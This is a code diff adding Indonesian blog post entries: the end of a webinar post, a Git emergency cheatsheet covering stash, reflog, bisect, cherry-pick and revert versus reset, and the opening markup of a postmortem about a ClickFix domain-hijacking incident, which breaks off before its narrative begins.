+            <a href="https://youtu.be/GOMbDAFmD-s?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Tonton Rekaman YouTube <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+            <a href="https://docs.google.com/presentation/d/1da5uz69oyHXmcXYrkpo7Sifyz4NvPsrttZgCo_WvW-A/edit?usp=sharing&amp;ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Lihat Slide Materi <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+          </div>
+        </div>
+      </div>
+
+      <div class="wd-cta">
+        <div>
+          <p class="wd-cta-title">Undang Sesi Webinar / Workshop AI &amp; Web Dev?</p>
+          <p class="wd-cta-desc">Mau mengundang gue di kampus, komunitas, atau perusahaan lo? Langsung DM "SPEAKER" di Instagram @adityafakhrii.</p>
+        </div>
+        <a href="https://instagram.com/adityafakhrii" target="_blank" rel="noopener noreferrer" class="wd-cta-btn">
+          DM @adityafakhrii
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg>
+        </a>
+      </div>
+    `,
+    date: "9 Des 2026",
+    readTime: "6 min read",
+    category: "Web & Coding",
+    author: "Aditya Fakhri Riansyah",
+    tags: ["Web Development", "React JS", "Vibe Coding", "Webinar", "Portfolio", "Roadmap"],
+    imageSrc: "/images/blog/roadmap-web-dev-react-sampai-vibe-coding.webp",
+    relatedPosts: ["roadmap-belajar-coding-2027", "cara-belajar-coding-tanpa-tutorial-hell", "awal-perjalanan-webinar-coding-2024-2025"],
+    isoDate: "2026-12-09T11:00:00.000Z",
+  },
+
+  "cheatsheet-5-perintah-git-darurat": {
+    title: "Cheatsheet 5 Perintah Git Penyelamat Saat Repo Berantakan",
+    excerpt: "Panduan darurat developer menghadapi skenario nyata Git: git stash, git reflog, git bisect, git cherry-pick, serta kapan wajib memakai git revert dibanding git reset --hard di branch tim.",
+    content: `
+      <style>
+        .gt-hero { padding: 2rem 1.85rem; border-radius: 1.15rem; background: linear-gradient(135deg, hsl(var(--muted)) 0%, hsl(var(--card)) 100%); border: 1px solid hsl(var(--border)); margin-bottom: 2.25rem; box-sizing: border-box; max-width: 100%; }
+        .gt-badge { display: inline-flex; align-items: center; gap: 0.45rem; font-size: 0.75rem; font-weight: 700; text-transform: uppercase; letter-spacing: 0.06em; padding: 0.28rem 0.75rem; border-radius: 9999px; background: hsl(var(--primary)/0.1); color: hsl(var(--primary)); margin-bottom: 0.9rem; }
+        .gt-hero p { font-size: 1.03rem; line-height: 1.72; color: hsl(var(--foreground)); margin: 0 0 0.85rem; }
+        .gt-hero p:last-child { margin-bottom: 0; }
+        .gt-hero a { color: hsl(var(--foreground)); font-weight: 700; text-decoration: underline; text-underline-offset: 3px; }
+        .gt-section-title { font-size: 1.38rem; font-weight: 800; color: hsl(var(--foreground)); margin: 2.5rem 0 1rem; padding-left: 0.85rem; border-left: 3.5px solid hsl(var(--foreground)); letter-spacing: -0.015em; display: flex; align-items: center; gap: 0.55rem; flex-wrap: wrap; }
+        .gt-num-pill { display: inline-flex; align-items: center; justify-content: center; font-size: 0.74rem; font-weight: 800; padding: 0.18rem 0.55rem; border-radius: 0.4rem; background: hsl(var(--foreground)); color: hsl(var(--background)); }
+        .gt-table-wrap { overflow-x: auto; -webkit-overflow-scrolling: touch; border: 1px solid hsl(var(--border)); border-radius: 0.85rem; margin: 1.1rem 0 1.85rem; background: hsl(var(--card)); max-width: 100%; }
+        .gt-table { width: 100%; border-collapse: collapse; font-size: 0.9rem; text-align: left; }
+        .gt-table th { background: hsl(var(--muted)/0.75); padding: 0.85rem 0.95rem; font-weight: 700; color: hsl(var(--foreground)); border-bottom: 1px solid hsl(var(--border)); white-space: nowrap; }
+        .gt-table td { padding: 0.85rem 0.95rem; border-bottom: 1px solid hsl(var(--border)/0.6); color: hsl(var(--muted-foreground)); vertical-align: top; line-height: 1.55; }
+        .gt-table tr:last-child td { border-bottom: none; }
+        .gt-table td strong { color: hsl(var(--foreground)); }
+        .gt-table code, .gt-note code, .gt-list-body code, .gt-hero code { font-size: 0.82rem; padding: 0.12rem 0.36rem; border-radius: 0.3rem; background: hsl(var(--muted)); color: hsl(var(--foreground)); border: 1px solid hsl(var(--border)/0.75); }
+        .gt-note { padding: 1.1rem 1.3rem; border-radius: 0.85rem; border: 1px solid hsl(var(--border)); background: hsl(var(--muted)/0.45); margin: 0.9rem 0 1.65rem; font-size: 0.94rem; line-height: 1.65; color: hsl(var(--foreground)); }
+        .gt-note ul { margin: 0.45rem 0 0; padding-left: 1.25rem; }
+        .gt-note li { margin-bottom: 0.35rem; }
+        .gt-note li:last-child { margin-bottom: 0; }
+        .gt-list { display: flex; flex-direction: column; gap: 0.75rem; margin: 1.1rem 0 1.85rem; }
+        .gt-list-item { display: flex; gap: 0.9rem; align-items: flex-start; padding: 1rem 1.15rem; border-radius: 0.85rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); }
+        .gt-list-num { flex-shrink: 0; width: 1.8rem; height: 1.8rem; border-radius: 0.45rem; background: hsl(var(--foreground)); color: hsl(var(--background)); font-weight: 800; font-size: 0.78rem; display: flex; align-items: center; justify-content: center; margin-top: 0.1rem; }
+        .gt-list-body { font-size: 0.94rem; line-height: 1.65; color: hsl(var(--muted-foreground)); }
+        .gt-list-body strong { color: hsl(var(--foreground)); }
+        .gt-cta { padding: 1.6rem 1.7rem; border-radius: 1rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 1rem; margin-top: 2rem; }
+        .gt-cta-title { font-size: 1.05rem; font-weight: 700; color: hsl(var(--foreground)); margin: 0 0 0.25rem; }
+        .gt-cta-desc { font-size: 0.92rem; color: hsl(var(--muted-foreground)); margin: 0; }
+        .gt-cta-btn { display: inline-flex; align-items: center; gap: 0.45rem; font-size: 0.88rem; font-weight: 700; padding: 0.6rem 1.05rem; border-radius: 0.65rem; border: 1.5px solid hsl(var(--foreground)); background: transparent; color: hsl(var(--foreground)); text-decoration: none; white-space: nowrap; transition: background 0.15s ease, color 0.15s ease; }
+        .gt-cta-btn:hover { background: hsl(var(--foreground)); color: hsl(var(--background)); }
+        @media (max-width: 640px) {
+          .gt-hero { padding: 1.4rem 1.15rem; }
+          .gt-table th, .gt-table td { padding: 0.72rem 0.75rem; font-size: 0.84rem; }
+          .gt-cta { padding: 1.35rem 1.15rem; }
+        }
+      </style>
+
+      <div class="gt-hero">
+        <div class="gt-badge">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="18" cy="18" r="3"/><circle cx="6" cy="6" r="3"/><path d="M13 6h3a2 2 0 0 1 2 2v7"/><line x1="6" y1="9" x2="6" y2="21"/></svg>
+          Git Emergency Cheatsheet
+        </div>
+        <p>Kalau lo mampir ke halaman ini gara-gara komen <strong>GIT</strong> di Instagram <a href="https://instagram.com/adityafakhrii" target="_blank" rel="noopener noreferrer">@adityafakhrii</a>, selamat datang!</p>
+        <p>Di tutorial dasar, Git kelihatan simpel banget: <code>git add .</code>, <code>git commit</code>, lalu <code>git push</code>. Tapi begitu masuk ke project nyata bareng tim dan deadline mepet, masalah yang sering kejadian justru kondisi darurat di tengah jalan.</p>
+        <p>Di cheatsheet ini gue rangkum <strong>5 perintah Git bawaan</strong> yang paling sering nyelametin kerjaan tanpa perlu panik clone ulang folder baru.</p>
+      </div>
+
+      <h2 class="gt-section-title">Ringkasan Cepat 5 Skenario Darurat</h2>
+      <div class="gt-table-wrap">
+        <table class="gt-table">
+          <thead>
+            <tr>
+              <th>Skenario Darurat</th>
+              <th>Perintah Utama</th>
+              <th>Tujuan</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td>Mendadak disuruh pindah branch saat kerjaan setengah jadi</td>
+              <td><code>git stash -u</code></td>
+              <td>Simpan perubahan sementara tanpa bikin commit sampah</td>
+            </tr>
+            <tr>
+              <td>Branch atau commit nggak sengaja terhapus / salah <code>reset --hard</code></td>
+              <td><code>git reflog</code></td>
+              <td>Lacak pergerakan <code>HEAD</code> dan pulihkan commit hilang</td>
+            </tr>
+            <tr>
+              <td>Muncul bug misterius, nggak tahu rusak sejak commit mana</td>
+              <td><code>git bisect</code></td>
+              <td>Cari commit penyebab bug lewat binary search otomatis</td>
+            </tr>
+            <tr>
+              <td>Butuh ambil 1 commit bugfix dari branch lain saja</td>
+              <td><code>git cherry-pick</code></td>
+              <td>Salin 1 commit spesifik tanpa merge isi branch lain</td>
+            </tr>
+            <tr>
+              <td>Salah push commit ke branch bersama tim (<code>main</code> / <code>dev</code>)</td>
+              <td><code>git revert</code></td>
+              <td>Batalkan efek commit dengan rapi tanpa merusak history tim</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+
+      <h2 class="gt-section-title"><span class="gt-num-pill">01</span> <code>git stash</code> — Laci Darurat Perubahan Setengah Jadi</h2>
+      <p><strong>Masalah:</strong> Lo lagi ngerjain fitur A yang masih berantakan dan belum layak di-commit, tiba-tiba PM minta cek bug di branch <code>main</code> sekarang juga.</p>
+
+      <div class="prompt-portfolio-prompt-wrapper">
+        <div class="prompt-portfolio-prompt-header">
+          <div style="display: flex; align-items: center; gap: 0.65rem;">
+            <div style="display: flex; align-items: center; gap: 0.35rem;">
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #EF4444; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #F59E0B; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #10B981; display: inline-block;"></span>
+            </div>
+            <span class="prompt-portfolio-prompt-tag">Git / Stash Workflow</span>
+          </div>
+          <button type="button" class="prompt-portfolio-copy-btn">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="display:inline-block;vertical-align:-2px;margin-right:4px;"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>Copy Command
+          </button>
+        </div>
+        <pre class="prompt-portfolio-prompt"># Simpan perubahan tracked + file baru (untracked) sekaligus kasih nama jelas
+git stash push -u -m "wip fitur filter"
+
+# Pindah ke branch lain dengan working directory bersih
+git switch main
+
+# Setelah selesai, balik ke branch awal dan ambil lagi perubahan lo
+git switch fitur-a
+git stash pop</pre>
+      </div>
+
+      <div class="gt-note">
+        <strong>Catatan penting:</strong>
+        <ul>
+          <li>Tambahkan <code>-u</code> (<code>--include-untracked</code>) agar file baru yang belum pernah di-<code>git add</code> tidak tertinggal.</li>
+          <li>Pakai <code>git stash list</code> kalau lo menyimpan lebih dari satu tumpukan stash.</li>
+        </ul>
+      </div>
+
+      <h2 class="gt-section-title"><span class="gt-num-pill">02</span> <code>git reflog</code> — Kotak Hitam Penyelamat Riwayat</h2>
+      <p><strong>Masalah:</strong> Lo salah menjalankan <code>git reset --hard</code>, atau nggak sengaja menghapus branch yang isinya hasil kerja berjam-jam.</p>
+      <p><code>git log</code> hanya menampilkan commit di cabang aktif saat ini, sedangkan <code>git reflog</code> mencatat <strong>semua pergerakan <code>HEAD</code> di mesin lokal</strong> (biasanya bertahan sekitar 90 hari), termasuk commit yang dianggap hilang.</p>
+
+      <div class="prompt-portfolio-prompt-wrapper">
+        <div class="prompt-portfolio-prompt-header">
+          <div style="display: flex; align-items: center; gap: 0.65rem;">
+            <div style="display: flex; align-items: center; gap: 0.35rem;">
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #EF4444; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #F59E0B; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #10B981; display: inline-block;"></span>
+            </div>
+            <span class="prompt-portfolio-prompt-tag">Git / Reflog Recovery</span>
+          </div>
+          <button type="button" class="prompt-portfolio-copy-btn">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="display:inline-block;vertical-align:-2px;margin-right:4px;"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>Copy Command
+          </button>
+        </div>
+        <pre class="prompt-portfolio-prompt"># 1. Lihat riwayat lengkap perpindahan HEAD di lokal
+git reflog
+
+# Contoh output:
+# a1b2c3d HEAD@{0}: reset: moving to HEAD~3
+# f9e8d7c HEAD@{1}: commit: selesai integrasi midtrans webhook  &lt;-- target aman!
+
+# 2. Pulihkan ke hash tepat sebelum tragedi
+git reset --hard f9e8d7c</pre>
+      </div>
+
+      <p>Atau kalau mau lebih aman dulu tanpa menimpa posisi sekarang, buat branch baru langsung dari hash target:</p>
+      <div class="prompt-portfolio-prompt-wrapper">
+        <div class="prompt-portfolio-prompt-header">
+          <div style="display: flex; align-items: center; gap: 0.65rem;">
+            <div style="display: flex; align-items: center; gap: 0.35rem;">
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #EF4444; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #F59E0B; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #10B981; display: inline-block;"></span>
+            </div>
+            <span class="prompt-portfolio-prompt-tag">Git / Safe Recovery Branch</span>
+          </div>
+          <button type="button" class="prompt-portfolio-copy-btn">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="display:inline-block;vertical-align:-2px;margin-right:4px;"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>Copy Command
+          </button>
+        </div>
+        <pre class="prompt-portfolio-prompt">git switch -c recovery-midtrans f9e8d7c</pre>
+      </div>
+
+      <h2 class="gt-section-title"><span class="gt-num-pill">03</span> <code>git bisect</code> — Binary Search Pencari Biang Bug</h2>
+      <p><strong>Masalah:</strong> Fitur login kemarin normal, tapi setelah puluhan commit hari ini tiba-tiba error dan nggak ada yang tahu persis commit mana yang bikin rusak. Biarkan Git membagi dua rentang riwayat (<em>binary search</em>) otomatis:</p>
+
+      <div class="prompt-portfolio-prompt-wrapper">
+        <div class="prompt-portfolio-prompt-header">
+          <div style="display: flex; align-items: center; gap: 0.65rem;">
+            <div style="display: flex; align-items: center; gap: 0.35rem;">
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #EF4444; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #F59E0B; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #10B981; display: inline-block;"></span>
+            </div>
+            <span class="prompt-portfolio-prompt-tag">Git / Bisect Debugging</span>
+          </div>
+          <button type="button" class="prompt-portfolio-copy-btn">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="display:inline-block;vertical-align:-2px;margin-right:4px;"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>Copy Command
+          </button>
+        </div>
+        <pre class="prompt-portfolio-prompt"># 1. Mulai mode bisect
+git bisect start
+
+# 2. Tandai commit sekarang bermasalah
+git bisect bad
+
+# 3. Tandai hash commit lama yang lo yakin masih aman
+git bisect good &lt;HASH_AMAN&gt;
+
+# 4. Git otomatis checkout commit di tengah. Tes aplikasi lo, lalu tandai:
+git bisect good   # jika ternyata masih aman
+git bisect bad    # jika di titik ini sudah error
+
+# Ulangi 3-5 kali sampai Git mengumumkan commit penyebab utamanya!
+
+# 5. WAJIB keluar dari mode bisect setelah selesai
+git bisect reset</pre>
+      </div>
+
+      <h2 class="gt-section-title"><span class="gt-num-pill">04</span> <code>git cherry-pick</code> — Comot 1 Commit Bugfix Secara Selektif</h2>
+      <p><strong>Masalah:</strong> Di branch <code>feat/dashboard</code> (yang belum siap rilis ke production), lo ternyata sempat bikin 1 commit perbaikan bug penting yang mendesak harus segera naik ke <code>main</code>.</p>
+
+      <div class="prompt-portfolio-prompt-wrapper">
+        <div class="prompt-portfolio-prompt-header">
+          <div style="display: flex; align-items: center; gap: 0.65rem;">
+            <div style="display: flex; align-items: center; gap: 0.35rem;">
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #EF4444; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #F59E0B; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #10B981; display: inline-block;"></span>
+            </div>
+            <span class="prompt-portfolio-prompt-tag">Git / Cherry-Pick Fix</span>
+          </div>
+          <button type="button" class="prompt-portfolio-copy-btn">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="display:inline-block;vertical-align:-2px;margin-right:4px;"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>Copy Command
+          </button>
+        </div>
+        <pre class="prompt-portfolio-prompt"># 1. Cari hash commit spesifik dari branch sumber
+git log feat/dashboard --oneline -n 10
+
+# 2. Pindah ke branch tujuan
+git switch main
+
+# 3. Ambil hanya 1 commit tersebut
+git cherry-pick &lt;HASH_COMMIT_FIX&gt;</pre>
+      </div>
+
+      <div class="gt-note">
+        <strong>Catatan:</strong> Jika muncul conflict, selesaikan bagian yang bentrok, jalankan <code>git add .</code>, lalu lanjutkan dengan <code>git cherry-pick --continue</code>.
+      </div>
+
+      <h2 class="gt-section-title"><span class="gt-num-pill">05</span> <code>git revert</code> vs <code>git reset --hard</code> di Branch Tim</h2>
+      <p>Ini kesalahan yang paling sering bikin konflik massal dalam satu tim engineering:</p>
+
+      <div class="gt-table-wrap">
+        <table class="gt-table">
+          <thead>
+            <tr>
+              <th>Aspek</th>
+              <th><code>git reset --hard &lt;hash&gt;</code></th>
+              <th><code>git revert &lt;hash&gt;</code></th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><strong>Cara kerja</strong></td>
+              <td>Menghapus commit setelah hash target dari riwayat</td>
+              <td>Tetap menyimpan commit lama, lalu membuat 1 commit baru kebalikannya</td>
+            </tr>
+            <tr>
+              <td><strong>Riwayat commit</strong></td>
+              <td>Berubah / ditulis ulang</td>
+              <td>Utuh dan aman</td>
+            </tr>
+            <tr>
+              <td><strong>Push ke remote</strong></td>
+              <td>Membutuhkan <code>git push --force</code></td>
+              <td>Cukup <code>git push</code> normal</td>
+            </tr>
+            <tr>
+              <td><strong>Kapan dipakai</strong></td>
+              <td><strong>Hanya</strong> di branch lokal pribadi yang belum dipakai rekan tim</td>
+              <td><strong>Wajib</strong> saat commit sudah ter-push ke branch tim (<code>main</code> / <code>staging</code> / <code>dev</code>)</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+
+      <p>Contoh membatalkan 1 commit bermasalah yang sudah ter-push ke branch tim:</p>
+      <div class="prompt-portfolio-prompt-wrapper">
+        <div class="prompt-portfolio-prompt-header">
+          <div style="display: flex; align-items: center; gap: 0.65rem;">
+            <div style="display: flex; align-items: center; gap: 0.35rem;">
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #EF4444; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #F59E0B; display: inline-block;"></span>
+              <span style="width: 10px; height: 10px; border-radius: 50%; background: #10B981; display: inline-block;"></span>
+            </div>
+            <span class="prompt-portfolio-prompt-tag">Git / Safe Revert on Shared Branch</span>
+          </div>
+          <button type="button" class="prompt-portfolio-copy-btn">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="display:inline-block;vertical-align:-2px;margin-right:4px;"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>Copy Command
+          </button>
+        </div>
+        <pre class="prompt-portfolio-prompt">git revert &lt;HASH_COMMIT_SALAH&gt;
+git push</pre>
+      </div>
+      <p>Dengan <code>git revert</code>, rekan tim lain cukup <code>git pull</code> seperti biasa tanpa error history bercabang.</p>
+
+      <h2 class="gt-section-title">Kebiasaan Anti-Panik Sebelum Eksekusi Perintah Berisiko</h2>
+      <div class="gt-list">
+        <div class="gt-list-item">
+          <div class="gt-list-num">01</div>
+          <div class="gt-list-body">Jalankan <code>git status</code> sebelum dan sesudah pindah branch.</div>
+        </div>
+        <div class="gt-list-item">
+          <div class="gt-list-num">02</div>
+          <div class="gt-list-body">Biasakan bikin branch cadangan sementara (<code>git branch backup-sementara</code>) sebelum mencoba perintah destruktif seperti <code>reset --hard</code> atau <code>rebase</code>.</div>
+        </div>
+        <div class="gt-list-item">
+          <div class="gt-list-num">03</div>
+          <div class="gt-list-body">Simpan cheatsheet ini biar saat ketemu masalah di jam mepet, lo tinggal cek alurnya di sini.</div>
+        </div>
+      </div>
+
+      <div class="gt-cta">
+        <div>
+          <p class="gt-cta-title">Follow @adityafakhrii</p>
+          <p class="gt-cta-desc">Untuk cheatsheet developer, Git workflow, dan tips software engineering lainnya.</p>
+        </div>
+        <a href="https://instagram.com/adityafakhrii" target="_blank" rel="noopener noreferrer" class="gt-cta-btn">
+          Kunjungi @adityafakhrii
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg>
+        </a>
+      </div>
+    `,
+    date: "9 Des 2026",
+    readTime: "7 min read",
+    category: "Web & Coding",
+    author: "Aditya Fakhri Riansyah",
+    tags: ["Git", "Cheatsheet", "Version Control", "Developer Workflow", "Debugging"],
+    imageSrc: "/images/blog/cheatsheet-5-perintah-git-darurat.webp",
+    relatedPosts: ["cheat-sheet-10-workflow-developer", "template-workflow-ide-ai-coding-deploy", "cara-belajar-coding-tanpa-tutorial-hell"],
+    isoDate: "2026-12-09T10:00:00.000Z",
+  },
+
+  "kronologi-insiden-domain-clickfix": {
+    title: "Kronologi Insiden Pembajakan Domain & Jebakan Malware ClickFix (Studi Kasus Nyata)",
+    excerpt: "Postmortem lengkap insiden pembajakan nameserver 4 domain di akun registrar dengan jebakan captcha palsu ClickFix PowerShell, proses investigasi DNS/RDAP, hingga pemulihan total dalam 3 jam.",
+    content: `
+      <style>
+        .sec-hero { padding: 2rem 1.85rem; border-radius: 1.15rem; background: linear-gradient(135deg, hsl(var(--muted)) 0%, hsl(var(--card)) 100%); border: 1px solid hsl(var(--border)); margin-bottom: 2.25rem; box-sizing: border-box; max-width: 100%; }
+        .sec-badge { display: inline-flex; align-items: center; gap: 0.45rem; font-size: 0.75rem; font-weight: 700; text-transform: uppercase; letter-spacing: 0.06em; padding: 0.28rem 0.75rem; border-radius: 9999px; background: hsl(var(--primary)/0.1); color: hsl(var(--primary)); margin-bottom: 0.9rem; }
+        .sec-hero p { font-size: 1.03rem; line-height: 1.72; color: hsl(var(--foreground)); margin: 0 0 0.85rem; }
+        .sec-hero p:last-child { margin-bottom: 0; }
+        .sec-section-title { font-size: 1.38rem; font-weight: 800; color: hsl(var(--foreground)); margin: 2.5rem 0 1rem; padding-left: 0.85rem; border-left: 3.5px solid hsl(var(--foreground)); letter-spacing: -0.015em; }
+        .sec-summary { padding: 1.35rem 1.45rem; border-radius: 0.95rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); margin: 1.15rem 0 2rem; }
+        .sec-summary ul { margin: 0; padding-left: 1.2rem; }
+        .sec-summary li { font-size: 0.94rem; line-height: 1.65; color: hsl(var(--muted-foreground)); margin-bottom: 0.5rem; }
+        .sec-summary li:last-child { margin-bottom: 0; }
+        .sec-summary strong { color: hsl(var(--foreground)); }
+        .sec-summary code, .sec-phase code, .sec-list-body code, .sec-box code { font-size: 0.82rem; padding: 0.12rem 0.36rem; border-radius: 0.3rem; background: hsl(var(--muted)); color: hsl(var(--foreground)); border: 1px solid hsl(var(--border)/0.75); }
+        .sec-timeline { display: flex; flex-direction: column; gap: 1rem; margin: 1.2rem 0 2.2rem; }
+        .sec-phase { padding: 1.25rem 1.35rem; border-radius: 0.95rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); box-sizing: border-box; }
+        .sec-phase-head { display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 0.5rem; margin-bottom: 0.65rem; }
+        .sec-phase-title { font-size: 1.03rem; font-weight: 800; color: hsl(var(--foreground)); margin: 0; display: flex; align-items: center; gap: 0.55rem; }
+        .sec-phase-num { display: inline-flex; align-items: center; justify-content: center; font-size: 0.72rem; font-weight: 800; padding: 0.18rem 0.52rem; border-radius: 0.4rem; background: hsl(var(--foreground)); color: hsl(var(--background)); }
+        .sec-phase-time { font-size: 0.78rem; font-weight: 700; padding: 0.18rem 0.55rem; border-radius: 9999px; background: hsl(var(--muted)); color: hsl(var(--muted-foreground)); border: 1px solid hsl(var(--border)); }
+        .sec-phase ul, .sec-phase ol { margin: 0.45rem 0 0; padding-left: 1.25rem; }
+        .sec-phase li { font-size: 0.93rem; line-height: 1.65; color: hsl(var(--muted-foreground)); margin-bottom: 0.4rem; }
+        .sec-phase li:last-child { margin-bottom: 0; }
+        .sec-phase strong { color: hsl(var(--foreground)); }
+        .sec-warning-box { margin: 0.85rem 0; padding: 1rem 1.15rem; border-radius: 0.75rem; border: 1.5px solid #ef4444; background: rgba(239, 68, 68, 0.08); }
+        .sec-warning-label { font-size: 0.75rem; font-weight: 800; text-transform: uppercase; letter-spacing: 0.05em; color: #ef4444; margin: 0 0 0.45rem; }
+        .sec-warning-code { margin: 0; padding: 0.85rem 1rem; border-radius: 0.55rem; background: hsl(var(--background)); border: 1px solid hsl(var(--border)); font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace; font-size: 0.8rem; line-height: 1.6; color: hsl(var(--foreground)); overflow-x: auto; white-space: pre-wrap; word-break: break-all; user-select: none; }
+        .sec-list { display: flex; flex-direction: column; gap: 0.8rem; margin: 1.1rem 0 2rem; }
+        .sec-list-item { display: flex; gap: 0.95rem; align-items: flex-start; padding: 1.05rem 1.2rem; border-radius: 0.85rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); }
+        .sec-list-num { flex-shrink: 0; width: 1.85rem; height: 1.85rem; border-radius: 0.5rem; background: hsl(var(--foreground)); color: hsl(var(--background)); font-weight: 800; font-size: 0.8rem; display: flex; align-items: center; justify-content: center; margin-top: 0.1rem; }
+        .sec-list-body { font-size: 0.94rem; line-height: 1.65; color: hsl(var(--muted-foreground)); }
+        .sec-list-body strong { color: hsl(var(--foreground)); }
+        .sec-box { padding: 1.35rem 1.45rem; border-radius: 0.95rem; border: 1px solid hsl(var(--border)); background: hsl(var(--muted)/0.45); margin: 1.25rem 0 2rem; }
+        .sec-box ul { margin: 0; padding-left: 1.2rem; }
+        .sec-box li { font-size: 0.94rem; line-height: 1.68; color: hsl(var(--foreground)); margin-bottom: 0.55rem; }
+        .sec-box li:last-child { margin-bottom: 0; }
+        .sec-cta { padding: 1.6rem 1.7rem; border-radius: 1rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 1rem; margin-top: 2rem; }
+        .sec-cta-title { font-size: 1.05rem; font-weight: 700; color: hsl(var(--foreground)); margin: 0 0 0.25rem; }
+        .sec-cta-desc { font-size: 0.92rem; color: hsl(var(--muted-foreground)); margin: 0; }
+        .sec-cta-btn { display: inline-flex; align-items: center; gap: 0.45rem; font-size: 0.88rem; font-weight: 700; padding: 0.6rem 1.05rem; border-radius: 0.65rem; border: 1.5px solid hsl(var(--foreground)); background: transparent; color: hsl(var(--foreground)); text-decoration: none; white-space: nowrap; transition: background 0.15s ease, color 0.15s ease; }
+        .sec-cta-btn:hover { background: hsl(var(--foreground)); color: hsl(var(--background)); }
+        @media (max-width: 640px) {
+          .sec-hero { padding: 1.4rem 1.15rem; }
+          .sec-phase, .sec-summary, .sec-box { padding: 1.05rem 1rem; }
+          .sec-cta { padding: 1.35rem 1.15rem; }
+        }
+      </style>
+
+      <div class="sec-hero">
+        <div class="sec-badge">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>
+          Security Incident Postmortem
+        </div>
